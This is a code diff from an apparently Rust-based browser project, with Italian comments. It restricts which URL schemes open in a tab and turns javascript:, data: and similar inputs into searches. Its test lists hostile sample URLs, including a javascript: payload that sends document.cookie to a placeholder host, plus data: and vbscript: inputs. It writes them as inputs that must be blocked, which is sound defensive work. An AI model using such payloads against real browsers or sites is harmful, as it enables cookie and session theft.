@@ -80,9 +80,9 @@ fn engine_template(id: &str, custom: &str) -> String {
 
 /// Nome breve di un sito (host senza `www.`), per le tessere della Home.
 pub fn host_label(url: &str) -> String {
-    let rest = url.split("://").nth(1).unwrap_or(url);
-    let host = rest.split(['/', '?', '#']).next().unwrap_or(rest);
-    host.trim_start_matches("www.").to_string()
+    crate::safe_text::url_authority(url)
+        .trim_start_matches("www.")
+        .to_string()
 }
 
 /// True se l'input e' un indirizzo (non una ricerca).
@@ -183,8 +183,21 @@ pub fn resolve_with(input: &str, engine: &str, custom: &str) -> String {
             sc.3.replace("%s", &encode(rest))
         };
     }
-    if s.contains("://") {
-        return s.to_string();
+    // solo schemi che si aprono in una scheda: `javascript:`, `data:` e gli altri (scritti,
+    // incollati o salvati in un segnalibro arrivato da fuori) diventano una ricerca
+    if let Some((scheme, _)) = s.split_once("://") {
+        let known = [
+            "https",
+            "http",
+            "chrust",
+            "file",
+            "chrome-extension",
+            "view-source:https",
+            "view-source:http",
+        ];
+        if known.iter().any(|k| scheme.eq_ignore_ascii_case(k)) {
+            return s.to_string();
+        }
     }
     if s.eq_ignore_ascii_case("localhost") || s.to_ascii_lowercase().starts_with("localhost:") {
         return format!("http://{s}");
@@ -296,6 +309,26 @@ mod tests {
             "https://mail.google.com"
         );
         assert_eq!(resolve_with("", "google", ""), crate::model::NEWTAB_URL);
+        // schemi che eseguono codice o aprono altri programmi: mai aperti, si cercano
+        for bad in [
+            "javascript:fetch('https://x.example/'+document.cookie)",
+            "JavaScript://%0Aalert(1)",
+            "data:text/html,<a href=https://x.example/>",
+            "edge://settings",
+            "ms-settings://x",
+            "vbscript:x://",
+        ] {
+            let got = resolve_with(bad, "google", "");
+            assert!(got.starts_with("https://www.google.com/search?q="), "{got}");
+        }
+        for good in [
+            "HTTPS://a.example/x",
+            "file:///C:/a.html",
+            "chrust://history",
+            "view-source:https://a.example/?t=1",
+        ] {
+            assert_eq!(resolve_with(good, "google", ""), good);
+        }
     }
 
     #[test]
